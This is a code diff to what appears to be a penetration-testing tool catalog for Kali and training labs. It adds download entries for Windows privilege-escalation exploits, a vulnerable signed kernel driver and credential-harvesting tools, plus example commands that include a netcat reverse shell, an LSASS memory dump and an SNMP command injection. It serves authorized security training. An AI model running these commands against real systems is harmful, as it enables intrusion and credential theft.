+    { key: 'ligolo-agent-lin', label: 'ligolo-agent-lin', category: 'Tunnel', os: 'linux', class: 'stage-lin', gh_repo: 'nicocha30/ligolo-ng', gh_asset: 'ligolo-ng_agent_.*linux_amd64.*\\.tar\\.gz$', extract_member: '(^|/)agent$', dest: 'agent', bins: ['agent'], source: 'nicocha30/ligolo-ng', license: 'GPL-3.0', purpose: 'Ligolo-ng Linux target-side tunnel agent' },
     { key: 'chisel-win', label: 'chisel-win', category: 'Tunnel', os: 'windows', class: 'stage-win',
       gh_repo: 'jpillora/chisel', gh_asset: 'chisel_.*_windows_amd64\\.(zip|gz)$', extract_member: 'chisel\\.exe$', dest: 'chisel.exe', bins: ['chisel.exe'], source: 'jpillora/chisel', license: 'MIT', purpose: 'Chisel Windows client for reverse SOCKS / port-forward pivoting', av_note: AV },
     { key: 'printspoofer', label: 'PrintSpoofer', category: 'Windows privesc', os: 'windows', class: 'stage-win',
@@ -473,6 +527,8 @@
       url: 'https://github.com/ohpe/juicy-potato/releases/latest/download/JuicyPotato.exe', dest: 'JuicyPotato.exe', bins: ['JuicyPotato.exe'], source: 'ohpe/juicy-potato', license: 'GPL-3.0', purpose: 'SeImpersonate -> SYSTEM on legacy Windows (Server 2016 / Win10 < 1809)', av_note: AV },
     { key: 'juicypotatong', label: 'JuicyPotatoNG', category: 'Windows privesc', os: 'windows', class: 'stage-win',
       url: 'https://github.com/antonioCoco/JuicyPotatoNG/releases/latest/download/JuicyPotatoNG.zip', extract_member: 'JuicyPotatoNG\\.exe$', dest: 'JuicyPotatoNG.exe', bins: ['JuicyPotatoNG.exe'], source: 'antonioCoco/JuicyPotatoNG', license: 'MIT', purpose: 'Modern DCOM/BITS SeImpersonate -> SYSTEM privilege escalation', av_note: AV },
+    { key: 'sigmapotato', label: 'SigmaPotato', category: 'Windows privesc', os: 'windows', class: 'stage-win',
+      gh_repo: 'tylerdotrar/SigmaPotato', gh_asset: 'SigmaPotato\\.exe$', dest: 'SigmaPotato.exe', bins: ['SigmaPotato.exe', 'sigmapotato.exe'], source: 'tylerdotrar/SigmaPotato', license: 'MIT', purpose: 'SeImpersonate / RPCSS -> SYSTEM privilege escalation (.NET 4.x)', av_note: AV },
     { key: 'accesschk', label: 'accesschk', category: 'Windows privesc', os: 'windows', class: 'stage-win',
       url: 'https://download.sysinternals.com/files/AccessChk.zip', extract_member: 'accesschk64\\.exe$', dest: 'accesschk64.exe', bins: ['accesschk64.exe', 'accesschk.exe'], source: 'Sysinternals', license: 'Sysinternals EULA', purpose: 'Inspect Windows service, file, and registry DACLs from command line' },
     { key: 'certify', label: 'Certify', category: 'AD', os: 'windows', class: 'stage-win',
@@ -494,6 +550,16 @@
       url: 'https://raw.githubusercontent.com/samratashok/nishang/master/Shells/Invoke-PowerShellTcp.ps1', dest: 'Invoke-PowerShellTcp.ps1', bins: ['Invoke-PowerShellTcp.ps1', 'rev.ps1'], source: 'samratashok/nishang', license: 'GPL-3.0', purpose: 'Nishang PowerShell interactive reverse shell script (stager / rev.ps1)', av_note: AV },
     { key: 'azure-adconnect', label: 'Azure-ADConnect', category: 'AD', os: 'windows', class: 'stage-win',
       url: 'https://raw.githubusercontent.com/Hackplayers/PsCabesha-tools/master/Privesc/Azure-ADConnect.ps1', dest: 'Azure-ADConnect.ps1', bins: ['Azure-ADConnect.ps1', 'Azure-AD-Connect.ps1', 'Get-MSOLCredentials.ps1'], source: 'Hackplayers/PsCabesha-tools', license: 'GPL-3.0', purpose: 'Extract and decrypt MSOL sync credentials from local Entra / Azure AD Connect ADSync DB', av_note: AV },
+    { key: 'eoploaddriver', label: 'EoPLoadDriver', category: 'Windows privesc', os: 'windows', class: 'stage-win',
+      build: 'mingw-eoploaddriver', dest: 'EoPLoadDriver.exe', bins: ['EoPLoadDriver.exe', 'eoploaddriver.exe', 'eoploaddriver'], source: 'Tarlogic / MinGW cross-build', license: 'MIT', purpose: 'Loads a kernel driver via SeLoadDriverPrivilege (auto-compiled with mingw-w64 into www/)', av_note: AV },
+    { key: 'exploitcapcom', label: 'ExploitCapcom', category: 'Windows privesc', os: 'windows', class: 'stage-win',
+      build: 'mingw-exploitcapcom', dest: 'ExploitCapcom.exe', bins: ['ExploitCapcom.exe', 'exploitcapcom.exe', 'exploitcapcom'], source: 'tandasat/ExploitCapcom / MinGW cross-build', license: 'MIT', purpose: 'Triggers SYSTEM token elevation via loaded Capcom.sys IOCTL with CLI command support (auto-compiled with mingw-w64)', av_note: AV },
+    { key: 'capcom.sys', label: 'Capcom.sys', category: 'Windows privesc', os: 'windows', class: 'stage-win',
+      url: 'https://github.com/magicsword-io/LOLDrivers/raw/main/drivers/73c98438ac64a68e88b7b0afd11ba140.bin', sha256: 'da6ca1fb539f825ca0f012ed6976baf57ef9c70143b7a1e88b4650bf7a925e24', dest: 'Capcom.sys', bins: ['Capcom.sys', 'capcom.sys'], source: 'LOLDrivers (magicsword-io) pinned SHA-256', license: 'proprietary', purpose: 'Signed vulnerable kernel driver paired with SeLoadDriverPrivilege + ExploitCapcom', av_note: AV },
+    { key: 'semanagevolumeexploit', label: 'SeManageVolumeExploit', category: 'Windows privesc', os: 'windows', class: 'stage-win',
+      gh_repo: 'CsEnox/SeManageVolumeExploit', gh_asset: 'SeManageVolumeExploit.*\\.(zip|exe)$', extract_member: 'SeManageVolumeExploit\\.exe$', dest: 'SeManageVolumeExploit.exe', bins: ['SeManageVolumeExploit.exe', 'semanagevolumeexploit.exe', 'semanagevolumeexploit'], source: 'CsEnox/SeManageVolumeExploit', license: 'MIT', purpose: 'Grants full read/write permissions across the system volume via SeManageVolumePrivilege', av_note: AV },
+    { key: 'tzres.dll', label: 'tzres.dll', category: 'Windows privesc', os: 'windows', class: 'stage-win',
+      build: 'mingw-tzres-dll', dest: 'tzres.dll', bins: ['tzres.dll'], source: 'mingw-w64 generic command-runner DLL', license: 'MIT', purpose: 'Generic x64 runner DLL (executes C:\\Windows\\Temp\\tzres.cmd once under SYSTEM via SeManageVolume / SeRestore)', av_note: AV },
   ];
   MAT.forEach(function (e) {
     if (e.on_kali === undefined) e.on_kali = false;
@@ -507,7 +573,14 @@
   // Staged tool aliases
   A['oledump.py'] = A.oledump;
   A.PrintSpoofer = A.printspoofer;
+  A.Rubeus = A.rubeus;
+  A['Rubeus.exe'] = A.rubeus;
+  A['jdwp_shellifier.py'] = A['jdwp-shellifier'];
+  A['jdwp-shellifier.py'] = A['jdwp-shellifier'];
   A.JuicyPotatoNG = A.juicypotatong;
+  A.SigmaPotato = A.sigmapotato;
+  A['default-jdk-headless'] = A.jdb;
+  A.openjdk = A.jdb;
   A.Watson = A.watson;
   A['les.sh'] = A['linux-exploit-suggester'];
   A.les = A['linux-exploit-suggester'];
@@ -516,13 +589,14 @@
   ['ligolo-agent', 'ligolo-proxy'].forEach(function (n) { if (!A[n]) A[n] = A['ligolo-ng']; });
 
   // -- 4. Shells + OS-native binaries - nothing to install/stage; present by definition.
-  ['bash', 'sh', 'cmd', 'powershell', 'pwsh', 'stty', 'script', 'sudo', 'wmic', 'sc', 'reg',
+  ['bash', 'sh', 'cmd', 'powershell', 'pwsh', 'stty', 'script', 'sudo', 'su', 'wmic', 'sc', 'reg',
    'icacls', 'certutil', 'msiexec', 'lxc',
    'cat', 'grep', 'find', 'ln', 'tar', 'unzip', 'strings', 'uname', 'ip', 'systemctl',
    'busctl', 'sudoedit', 'screen', 'tmux', 'git', 'python', 'python2', 'debugfs', 'ruby', 'gpg', 'docker',
    'kubectl', 'aws', 'az', 'gcloud', 'wsl', 'net', 'schtasks', 'type', 'diskshadow',
    'fodhelper', 'procmon', 'sqlplus', 'burp', 'graphql', 'barmie', 'quiche-client',
-   'ifconfig', 'ipconfig', 'netstat', 'route', 'arp', 'unshadow', 'runas', 'robocopy'].forEach(function (n) {
+   'ifconfig', 'ipconfig', 'netstat', 'route', 'arp', 'unshadow', 'runas', 'robocopy',
+   'doas', 'ansible-playbook', 'borg', 'restic', 'composer', 'objdump', 'strace', 'nm', 'readelf'].forEach(function (n) {
     if (!A[n]) A[n] = { key: n, label: n, category: 'Built-in', os: 'multi', class: 'builtin',
       on_kali: true, install: '', canonical: n, variants: [n], source: '', license: '', purpose: 'shell / OS-native binary' };
   });
@@ -535,8 +609,10 @@
   A.wmiexec = A.wmiexec || A['impacket-wmiexec'];
   A.dcomexec = A.dcomexec || A['impacket-dcomexec'];
   A['owneredit.py'] = A['owneredit.py'] || A['impacket-owneredit'];
+  A.ilspycmd = A.ilspycmd || A['mono-utils'];
   A.impacket = A.impacket || A['impacket-secretsdump'];
   A.msfconsole = A.msfconsole || A.metasploit;
+  A.xfreerdp3 = A.xfreerdp3 || A.xfreerdp;
   // Debian dropped the standalone `ntpdate` package; the command now ships in `ntpsec-ntpdate`. Install-if-missing.
   A.ntpdate = A.ntpdate || { key: 'ntpdate', label: 'ntpdate', category: 'Support', os: 'linux', class: 'apt',
     on_kali: false, install: 'sudo apt install -y ntpsec-ntpdate', bins: ['ntpdate'], canonical: 'ntpdate', variants: ['ntpdate'], source: 'kali/ntpsec-ntpdate', license: '', purpose: 'clock sync before Kerberos (KRB_AP_ERR_SKEW)' };
@@ -587,6 +663,7 @@
     '7z2john': 'Extract a crackable hash from a 7-Zip archive.',
     rar2john: 'Extract a crackable hash from a RAR archive.',
     zip2john: 'Extract a crackable hash from a ZIP archive.',
+    fcrackzip: 'Test dictionary wordlists directly against legacy ZipCrypto ZIP archives.',
     ssh2john: 'Extract a crackable hash from an encrypted SSH private key.',
     keepass2john: 'Extract a crackable hash from a KeePass .kdbx database.',
     gpg2john: 'Extract a crackable hash from an encrypted GPG private key.',
@@ -734,6 +811,7 @@
     pspy: 'Watches processes and scheduled tasks on Linux in real time without root, great for catching cron jobs and commands that run as other users.',
     socat: 'A more capable netcat. Build encrypted shells, relays, and port-forwards, and upgrade a basic reverse shell into a stable interactive (TTY) one.',
     winpeas: 'The Windows counterpart to linPEAS. Enumerates the host for privilege-escalation paths, weak service configs, stored creds, tokens, and more.',
+    'winpeas-any': 'Architecture-independent .NET build of winPEAS (winPEASany.exe) that runs across both x64 and x86 Windows hosts.',
     'winpeas-bat': 'A .bat build of winPEAS for constrained Windows shells where the .exe won’t run, same privilege-escalation enumeration.',
     seatbelt: 'A C# host-survey tool that collects dozens of security-relevant details from a Windows machine (creds, tokens, configs) to find privesc and lateral-movement leads.',
     powerview: 'A PowerShell toolkit for Active Directory recon, enumerate users, groups, ACLs, trusts, and sessions directly from a compromised Windows host.',
@@ -767,6 +845,7 @@
     'impacket-raisechild': 'Automates a child-to-parent domain escalation across a forest trust, elevating from child-domain admin to enterprise admin.',
     'impacket-goldenpac': 'Exploits MS14-068 to forge a privileged Kerberos ticket from a normal user, instantly escalating to Domain Admin on unpatched DCs.',
     'impacket-smbserver': 'Spins up a quick SMB server on Kali, used to serve files to targets and to capture NetNTLM hashes from incoming authentication.',
+    'impacket-smbclient': 'Impacket Python SMB client for listing, browsing, and downloading files from shares over Kerberos (-k), NTLM hashes (-hashes), or proxychains.',
     'impacket-dpapi': 'Decrypts Windows DPAPI-protected secrets (saved browser, RDP, and Wi-Fi credentials, vault blobs) once you have the user’s password or master key.',
   };
   Object.keys(DESC).forEach(function (k) { if (A[k]) A[k].desc = DESC[k]; });
@@ -777,10 +856,14 @@
     penelope: 'An advanced reverse-shell handler. Catches shells, auto-upgrades them to a full TTY, manages multiple sessions, logs everything, and transfers files.',
     ntpdate: 'Syncs your clock to the target or DC. Kerberos rejects tickets when clocks drift (KRB_AP_ERR_SKEW), so sync before AD attacks.',
     subl: 'Sublime Text (subl), a fast GUI code and text editor installed from Sublime HQ\'s official APT repository. Handy on Kali for editing multi-file exploits, inspecting decompiled source, and keeping structured engagement notes.',
+    jdb: 'The Java Debugger from default-jdk-headless (OpenJDK). Attach jdb to forwarded Java Debug Wire Protocol (JDWP) sockets to set breakpoints and evaluate expressions inside the target JVM.',
+    snmpset: 'SNMP write utility from the Kali snmp package. Pairs with writable RW community strings; numeric OIDs work on stock Kali and optional snmp-mibs-downloader enables symbolic MIB names.',
+    'snmp-mibs-downloader': 'Optional IETF MIB pack that translates numeric SNMP OIDs into human-readable names when enabled in /etc/snmp/snmp.conf (all OBOL moves also support numeric OIDs on stock Kali).',
+    sigmapotato: 'A modern .NET SeImpersonatePrivilege potato exploit for Windows that spawns SYSTEM commands or reverse shells via named-pipe / RPCSS impersonation alongside GodPotato and PrintSpoofer.',
   };
   Object.keys(MOREDESC).forEach(function (k) { if (A[k] && !(A[k].desc || '').trim()) A[k].desc = MOREDESC[k]; });
   var MOREEX = {
-    penelope: 'penelope 4444',
+    penelope: 'penelope -p 4444',
     subl: 'subl notes.md exploit.py',
     socat: 'socat file:`tty`,raw,echo=0 TCP-LISTEN:4444',
     linenum: './LinEnum.sh -t',
@@ -789,9 +872,14 @@
     powerview: 'Import-Module .\\PowerView.ps1; Get-DomainUser',
     procdump: 'procdump64.exe -accepteula -ma lsass.exe out.dmp',
     godpotato: 'GodPotato-NET4.exe -cmd "cmd /c whoami"',
+    sigmapotato: 'SigmaPotato.exe --Cmd "whoami"',
+    jdb: 'jdb -attach 127.0.0.1:8000',
+    javac: 'javac Exploit.java',
+    snmpset: 'snmpset -v2c -c private <target> 1.3.6.1.4.1.8072.1.3.2.2.1.2.4.116.101.115.116 s "/bin/sh"',
+    snmpbulkwalk: 'snmpbulkwalk -v2c -c public <target> .1.3.6.1.4.1.8072.1.3.2',
     'winpeas-bat': 'winPEAS.bat',
     'nc.exe': 'nc64.exe <lhost> 4444 -e cmd.exe',
-    ntpdate: 'sudo ntpdate <dc-ip>',
+    ntpdate: 'ntpsec-ntpdate -q <dc-ip>',
     wesng: 'wes.py systeminfo.txt',
     sharpsccm: 'SharpSCCM.exe get naa',
     sharpwsus: 'SharpWSUS.exe inspect',
@@ -867,6 +955,7 @@
     '7z2john': '7z2john secret.7z > hash.txt',
     rar2john: 'rar2john secret.rar > hash.txt',
     zip2john: 'zip2john secret.zip > hash.txt',
+    fcrackzip: 'fcrackzip -u -D -p rockyou.txt archive.zip',
     ssh2john: 'ssh2john id_rsa > ssh.hash',
     keepass2john: 'keepass2john Database.kdbx > kp.hash',
     gpg2john: 'gpg2john secret.asc > gpg.hash',
@@ -935,6 +1024,8 @@
     'impacket-wmiexec': 'impacket-wmiexec <domain>/<user>:<pass>@<target>',
     'impacket-gettgt': 'impacket-getTGT <domain>/<user>:<pass>',
     'impacket-smbserver': 'impacket-smbserver share . -smb2support',
+    'impacket-smbclient': 'impacket-smbclient <domain>/<user>:<pass>@<target>',
+    'winpeas-any': 'winPEASany.exe',
     certipy: 'certipy find -u <user>@<domain> -p <pass> -dc-ip <dc-ip>',
     bloodyad: 'bloodyAD -d <domain> -u <user> -p <pass> --host <dc-ip> get writable',
     coercer: 'coercer coerce -t <target> -l <lhost> -u <user> -p <pass>',
@@ -951,6 +1042,532 @@
     pypykatz: 'pypykatz lsa minidump lsass.dmp',
   };
   Object.keys(EXAMPLE).forEach(function (k) { if (A[k] && !A[k].example) A[k].example = EXAMPLE[k]; });
+
+  ([
+  {
+    "key": "libc6-dev-i386",
+    "label": "libc6-dev-i386",
+    "category": "Exploitation",
+    "os": "linux",
+    "class": "apt",
+    "install": "sudo apt install -y libc6-dev-i386",
+    "bins": [
+      "/usr/include/gnu/stubs-32.h"
+    ],
+    "canonical": "libc6-dev-i386",
+    "variants": [
+      "/usr/include/gnu/stubs-32.h",
+      "/usr/include/x86_64-linux-gnu/gnu/stubs-32.h",
+      "/usr/lib32/crt1.o"
+    ],
+    "source": "kali/libc6-dev-i386",
+    "license": "LGPL-2.1",
+    "purpose": "32-bit C library headers for compiling x86 binaries on x86_64 Linux",
+    "on_kali": false
+  },
+  {
+    "key": "runascs",
+    "label": "RunasCs",
+    "category": "Windows privesc",
+    "os": "windows",
+    "class": "stage-win",
+    "gh_repo": "antonioCoco/RunasCs",
+    "gh_asset": "RunasCs\\.zip$",
+    "dest": "RunasCs.exe",
+    "extract_member": "RunasCs\\.exe$",
+    "bins": [
+      "RunasCs.exe"
+    ],
+    "canonical": "RunasCs.exe",
+    "variants": [
+      "RunasCs.exe",
+      "RunasCs_net2.exe"
+    ],
+    "source": "antonioCoco/RunasCs",
+    "license": "GPL-3.0",
+    "purpose": "Alternate-credential command runner for non-interactive service contexts",
+    "on_kali": false,
+    "version": "latest",
+    "sha256": ""
+  },
+  {
+    "key": "powercat",
+    "label": "powercat.ps1",
+    "category": "Tunnel",
+    "os": "windows",
+    "class": "stage-win",
+    "url": "https://raw.githubusercontent.com/besimorhino/powercat/master/powercat.ps1",
+    "dest": "powercat.ps1",
+    "bins": [
+      "powercat.ps1"
+    ],
+    "canonical": "powercat.ps1",
+    "variants": [
+      "powercat.ps1"
+    ],
+    "source": "besimorhino/powercat",
+    "license": "BSD-2-Clause",
+    "purpose": "TCP/UDP relay and socket helper script for Windows sessions",
+    "on_kali": false,
+    "version": "latest",
+    "sha256": ""
+  },
+  {
+    "key": "lazagne",
+    "label": "LaZagne",
+    "category": "Credentials",
+    "os": "windows",
+    "class": "stage-win",
+    "gh_repo": "AlessandroZ/LaZagne",
+    "gh_asset": "LaZagne\\.exe$",
+    "dest": "LaZagne.exe",
+    "bins": [
+      "LaZagne.exe"
+    ],
+    "canonical": "LaZagne.exe",
+    "variants": [
+      "LaZagne.exe"
+    ],
+    "source": "AlessandroZ/LaZagne",
+    "license": "LGPL-3.0",
+    "purpose": "Local application credential auditing utility for Windows hosts",
+    "on_kali": false,
+    "version": "latest",
+    "sha256": ""
+  },
+  {
+    "key": "snaffler",
+    "label": "Snaffler",
+    "category": "Windows enum",
+    "os": "windows",
+    "class": "stage-win",
+    "gh_repo": "SnaffCon/Snaffler",
+    "gh_asset": "Snaffler\\.exe$",
+    "dest": "Snaffler.exe",
+    "bins": [
+      "Snaffler.exe"
+    ],
+    "canonical": "Snaffler.exe",
+    "variants": [
+      "Snaffler.exe"
+    ],
+    "source": "SnaffCon/Snaffler",
+    "license": "MIT",
+    "purpose": "File share and directory configuration scanner for Windows domains",
+    "on_kali": false,
+    "version": "latest",
+    "sha256": ""
+  }
+,
+  {
+    "key": "pkinittools",
+    "label": "pkinittools",
+    "category": "AD",
+    "os": "linux",
+    "class": "git",
+    "install": "git clone --depth 1 https://github.com/dirkjanm/PKINITtools",
+    "bins": [
+      "gettgtpkinit.py",
+      "getnthash.py",
+      "gets4uticket.py"
+    ],
+    "canonical": "gettgtpkinit.py",
+    "variants": [
+      "gettgtpkinit.py",
+      "getnthash.py",
+      "gets4uticket.py"
+    ],
+    "source": "dirkjanm/PKINITtools",
+    "license": "MIT",
+    "purpose": "Required after pywhisker Shadow Credentials injection when ADCS/Certipy is absent or PKINIT UnPAC-the-hash is needed.",
+    "on_kali": false
+  },
+  {
+    "key": "freerdp3-x11",
+    "label": "xfreerdp3",
+    "category": "Lateral",
+    "os": "linux",
+    "class": "apt",
+    "install": "sudo apt install -y freerdp3-x11",
+    "bins": [
+      "xfreerdp3"
+    ],
+    "canonical": "xfreerdp3",
+    "variants": [
+      "xfreerdp3"
+    ],
+    "source": "kali/freerdp3-x11",
+    "license": "Apache-2.0",
+    "purpose": "Rolling Kali removed freerdp2-x11 (xfreerdp); existing RDP commands fail unless xfreerdp3 is installed and preferred.",
+    "on_kali": false
+  },
+  {
+    "key": "ntpsec-ntpdate",
+    "label": "ntpsec-ntpdate",
+    "category": "Support",
+    "os": "linux",
+    "class": "apt",
+    "install": "sudo apt install -y ntpsec-ntpdate",
+    "bins": [
+      "ntpdate",
+      "ntpsec-ntpdate"
+    ],
+    "canonical": "ntpsec-ntpdate",
+    "variants": [
+      "ntpsec-ntpdate",
+      "ntpdate"
+    ],
+    "source": "kali/ntpsec-ntpdate",
+    "license": "BSD",
+    "purpose": "Listed in tools-install.js catalog yet omitted from arsenal.js buildInstallSh; stock Kali removed legacy ntpdate package.",
+    "on_kali": false
+  },
+  {
+    "key": "flare-floss",
+    "label": "floss",
+    "category": "Recon",
+    "os": "linux",
+    "class": "release-bin",
+    "gh_repo": "mandiant/flare-floss",
+    "gh_asset": "linux\\.zip$",
+    "bins": [
+      "floss"
+    ],
+    "canonical": "floss",
+    "variants": [
+      "floss"
+    ],
+    "source": "mandiant/flare-floss",
+    "license": "Apache-2.0",
+    "purpose": "Pre-foothold static string/stackstring extraction on compiled PE/ELF binaries downloaded from anonymous FTP or SMB.",
+    "on_kali": false
+  }
+,
+  {
+    "key": "irssi",
+    "label": "irssi",
+    "category": "Recon",
+    "os": "linux",
+    "class": "apt",
+    "install": "sudo apt install -y irssi",
+    "bins": [
+      "irssi"
+    ],
+    "canonical": "irssi",
+    "variants": [
+      "irssi"
+    ],
+    "source": "kali/irssi",
+    "license": "GPL-2.0",
+    "purpose": "Interactive fallback client for RFC-compliant IRC servers (InspIRCd/ngIRCd) alongside automated Python 3 handshake probe.",
+    "on_kali": false
+  },
+  {
+    "key": "binwalk",
+    "label": "binwalk",
+    "category": "Recon",
+    "os": "linux",
+    "class": "apt",
+    "install": "sudo apt install -y binwalk",
+    "bins": [
+      "binwalk"
+    ],
+    "canonical": "binwalk",
+    "variants": [
+      "binwalk"
+    ],
+    "source": "kali/binwalk",
+    "license": "MIT",
+    "purpose": "Pre-foothold static string/stackstring extraction on compiled PE/ELF binaries downloaded from anonymous FTP or SMB.",
+    "on_kali": false
+  },
+  {
+    "key": "keepassxc-cli",
+    "label": "keepassxc-cli",
+    "category": "Cracking",
+    "os": "linux",
+    "class": "apt",
+    "install": "sudo apt install -y keepassxc-minimal",
+    "bins": [
+      "keepassxc-cli"
+    ],
+    "canonical": "keepassxc-cli",
+    "variants": [
+      "keepassxc-cli"
+    ],
+    "source": "kali/keepassxc-minimal",
+    "license": "GPL-3.0",
+    "purpose": "Ensures offline .kdbx hash extraction and entry listing work without network access in arsenal.js.",
+    "on_kali": false
+  },
+  {
+    "key": "printspoofer32",
+    "label": "PrintSpoofer32.exe",
+    "category": "Windows privesc",
+    "os": "windows",
+    "class": "stage-win",
+    "url": "https://github.com/itm4n/PrintSpoofer/releases/latest/download/PrintSpoofer32.exe",
+    "dest": "PrintSpoofer32.exe",
+    "bins": [
+      "PrintSpoofer32.exe"
+    ],
+    "canonical": "PrintSpoofer32.exe",
+    "variants": [
+      "PrintSpoofer32.exe"
+    ],
+    "source": "itm4n/PrintSpoofer",
+    "license": "MIT",
+    "purpose": "Covers 32-bit x86 Windows standalone targets (such as UT99-class systems) and older .NET runtimes.",
+    "on_kali": false
+  },
+  {
+    "key": "godpotato-net2",
+    "label": "GodPotato-NET2.exe",
+    "category": "Windows privesc",
+    "os": "windows",
+    "class": "stage-win",
+    "url": "https://github.com/BeichenDream/GodPotato/releases/latest/download/GodPotato-NET2.exe",
+    "dest": "GodPotato-NET2.exe",
+    "bins": [
+      "GodPotato-NET2.exe"
+    ],
+    "canonical": "GodPotato-NET2.exe",
+    "variants": [
+      "GodPotato-NET2.exe"
+    ],
+    "source": "BeichenDream/GodPotato",
+    "license": "MIT",
+    "purpose": "Covers 32-bit x86 Windows standalone targets (such as UT99-class systems) and older .NET runtimes.",
+    "on_kali": false
+  }
+,
+  {
+    "key": "sweetpotato",
+    "label": "SweetPotato.exe",
+    "category": "Windows privesc",
+    "os": "windows",
+    "class": "stage-win",
+    "url": "https://raw.githubusercontent.com/Flangvik/SharpCollection/master/NetFramework_4.7_Any/SweetPotato.exe",
+    "dest": "SweetPotato.exe",
+    "bins": [
+      "SweetPotato.exe",
+      "sweetpotato.exe"
+    ],
+    "canonical": "SweetPotato.exe",
+    "variants": [
+      "SweetPotato.exe",
+      "sweetpotato.exe"
+    ],
+    "source": "CCob/SweetPotato (build: Flangvik/SharpCollection)",
+    "license": "MIT",
+    "purpose": "Used across 8 multi-host practice and Challenge Lab writeups as a SeImpersonatePrivilege fallback when WinRM/COM CLSID or service constraints affect JuicyPotato/PrintSpoofer alongside GodPotato.",
+    "on_kali": false
+  },
+  {
+    "key": "invoke-conptyshell",
+    "label": "Invoke-ConPtyShell.ps1",
+    "category": "Shells",
+    "os": "windows",
+    "class": "stage-win",
+    "url": "https://raw.githubusercontent.com/antonioCoco/ConPtyShell/master/Invoke-ConPtyShell.ps1",
+    "dest": "Invoke-ConPtyShell.ps1",
+    "bins": [
+      "Invoke-ConPtyShell.ps1"
+    ],
+    "canonical": "Invoke-ConPtyShell.ps1",
+    "variants": [
+      "Invoke-ConPtyShell.ps1"
+    ],
+    "source": "antonioCoco/ConPtyShell",
+    "license": "MIT",
+    "purpose": "Used in 3 PEN-200 Challenge Lab writeups to upgrade non-interactive Windows web/service shells into full interactive PTY sessions capable of running interactive console tools.",
+    "on_kali": false
+  },
+  {
+    "key": "pspy32",
+    "label": "pspy32",
+    "category": "Linux privesc",
+    "os": "linux",
+    "class": "stage-lin",
+    "url": "https://github.com/DominicBreuker/pspy/releases/latest/download/pspy32",
+    "dest": "pspy32",
+    "bins": [
+      "pspy32"
+    ],
+    "canonical": "pspy32",
+    "variants": [
+      "pspy32"
+    ],
+    "source": "DominicBreuker/pspy",
+    "license": "GPL-3.0",
+    "purpose": "download-arsenal.sh currently fetches and stages pspy64 only; 32-bit x86 Linux standalone or internal pivot hosts require pspy32 in $WWW.",
+    "on_kali": false
+  }
+,
+  {
+    "key": "plink.exe",
+    "label": "plink.exe",
+    "category": "Pivot",
+    "os": "windows",
+    "class": "stage-win",
+    "url": "https://the.earth.li/~sgtatham/putty/latest/w64/plink.exe",
+    "dest": "plink.exe",
+    "bins": [
+      "plink.exe"
+    ],
+    "canonical": "plink.exe",
+    "variants": [
+      "plink.exe"
+    ],
+    "source": "PuTTY (the.earth.li / kali windows-resources)",
+    "license": "MIT",
+    "purpose": "Referenced in 5 multi-host practice and Challenge Lab writeups for quick 127.0.0.1 Windows port-forwarding when outbound SSH is allowed; missing from OBOL.ARSENAL and OBOL.TOOL_STAGING.",
+    "on_kali": false
+  },
+  {
+    "key": "dirsearch",
+    "label": "dirsearch",
+    "category": "Web",
+    "os": "linux",
+    "class": "apt",
+    "install": "sudo apt install -y dirsearch",
+    "bins": [
+      "dirsearch"
+    ],
+    "canonical": "dirsearch",
+    "variants": [
+      "dirsearch"
+    ],
+    "source": "kali/dirsearch",
+    "license": "GPL-3.0",
+    "purpose": "Appears in 19 corpus writeups across A2, B, and C for rapid extension-aware web content discovery alongside feroxbuster/gobuster/ffuf.",
+    "on_kali": false
+  },
+  {
+    "key": "strace",
+    "label": "strace",
+    "category": "Linux privesc",
+    "os": "linux",
+    "class": "apt",
+    "install": "sudo apt install -y strace",
+    "bins": [
+      "strace"
+    ],
+    "canonical": "strace",
+    "variants": [
+      "strace"
+    ],
+    "source": "kali/strace",
+    "license": "LGPL-2.1",
+    "purpose": "ltrace and rar2john are provisioned in arsenal.js, whereas strace (syscall path inspection on custom SUID binaries) and unrar (extracting cracked RAR archives) are absent.",
+    "on_kali": false
+  },
+  {
+    "key": "unrar-free",
+    "label": "unrar-free",
+    "category": "Cracking",
+    "os": "linux",
+    "class": "apt",
+    "install": "sudo apt install -y unrar-free",
+    "bins": [
+      "unrar",
+      "unrar-free"
+    ],
+    "canonical": "unrar",
+    "variants": [
+      "unrar",
+      "unrar-free"
+    ],
+    "source": "kali/unrar-free",
+    "license": "GPL-2.0",
+    "purpose": "ltrace and rar2john are provisioned in arsenal.js, whereas strace (syscall path inspection on custom SUID binaries) and unrar (extracting cracked RAR archives) are absent.",
+    "on_kali": false
+  },
+  {
+    "key": "powermad",
+    "label": "PowerMad.ps1",
+    "category": "AD",
+    "os": "windows",
+    "class": "stage-win",
+    "url": "https://raw.githubusercontent.com/Kevin-Robertson/Powermad/master/Powermad.ps1",
+    "dest": "PowerMad.ps1",
+    "bins": [
+      "PowerMad.ps1",
+      "powermad.ps1"
+    ],
+    "canonical": "PowerMad.ps1",
+    "variants": [
+      "PowerMad.ps1",
+      "powermad.ps1",
+      "Powermad.ps1"
+    ],
+    "source": "Kevin-Robertson/Powermad",
+    "license": "BSD-3-Clause",
+    "purpose": "On-host PowerShell MachineAccountQuota helper (remote equivalent impacket-addcomputer is already provisioned).",
+    "on_kali": false
+  },
+  {
+    "key": "jwt_tool",
+    "label": "jwt_tool",
+    "category": "Web",
+    "os": "linux",
+    "class": "git",
+    "install": "git clone --depth 1 https://github.com/ticarpi/jwt_tool",
+    "bins": [
+      "jwt_tool.py",
+      "jwt_tool"
+    ],
+    "canonical": "jwt_tool.py",
+    "variants": [
+      "jwt_tool.py",
+      "jwt_tool"
+    ],
+    "source": "ticarpi/jwt_tool",
+    "license": "GPL-3.0",
+    "purpose": "CLI JWT tampering/cracking helper (pyjwt and OBOL Workbench JWT studio are already present).",
+    "on_kali": false
+  },
+  {
+    "key": "ldapdomaindump",
+    "label": "ldapdomaindump",
+    "category": "AD",
+    "os": "linux",
+    "class": "apt",
+    "install": "sudo apt install -y python3-ldapdomaindump",
+    "bins": [
+      "ldapdomaindump"
+    ],
+    "canonical": "ldapdomaindump",
+    "variants": [
+      "ldapdomaindump"
+    ],
+    "source": "kali/python3-ldapdomaindump",
+    "license": "MIT",
+    "purpose": "HTML/JSON LDAP dumper used in PG AD writeups (ldapsearch, windapsearch, and bloodhound-python are already provisioned).",
+    "on_kali": false
+  },
+  {
+    "key": "lse.sh",
+    "label": "lse.sh",
+    "category": "Linux privesc",
+    "os": "linux",
+    "class": "stage-lin",
+    "url": "https://github.com/diego-treitos/linux-smart-enumeration/releases/latest/download/lse.sh",
+    "dest": "lse.sh",
+    "bins": [
+      "lse.sh"
+    ],
+    "canonical": "lse.sh",
+    "variants": [
+      "lse.sh"
+    ],
+    "source": "diego-treitos/linux-smart-enumeration",
+    "license": "GPL-3.0",
